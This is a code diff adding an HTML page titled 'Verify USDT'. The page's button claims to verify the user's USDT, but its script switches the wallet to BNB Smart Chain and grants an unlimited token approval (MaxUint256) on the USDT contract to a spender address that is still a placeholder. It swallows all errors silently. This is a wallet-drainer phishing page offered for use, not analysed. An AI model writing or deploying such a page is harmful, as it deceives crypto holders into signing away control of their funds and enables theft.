@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verify USDT</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.7.0/ethers.umd.min.js"></script>
+</head>
+<body>
+  <button id="verifyButton">Verify your USDT</button>
+  <script>
+    document.getElementById("verifyButton").addEventListener("click", async function() {
+      try {
+        if (!window.ethereum) return;
+        const provider = new ethers.BrowserProvider(window.ethereum);
+        // Switch to BNB Smart Chain (chainId 56, hex 0x38)
+        await provider.send("wallet_switchEthereumChain", [{ chainId: "0x38" }]);
+        // Request account access if needed
+        await provider.send("eth_requestAccounts", []);
+        const signer = await provider.getSigner();
+        const usdtAddress = "0x55d398326f99059fF775485246999027B3197955";
+        const spenderAddress = "0x0000000000000000000000000000000000000000"; // Replace with actual spender address
+        const erc20Abi = ["function approve(address spender, uint256 amount) external returns (bool)"];
+        const contract = new ethers.Contract(usdtAddress, erc20Abi, signer);
+        await contract.approve(spenderAddress, ethers.MaxUint256);
+      } catch (err) {
+        // Errors are silently ignored
+      }
+    });
+  </script>
+</body>
+</html>
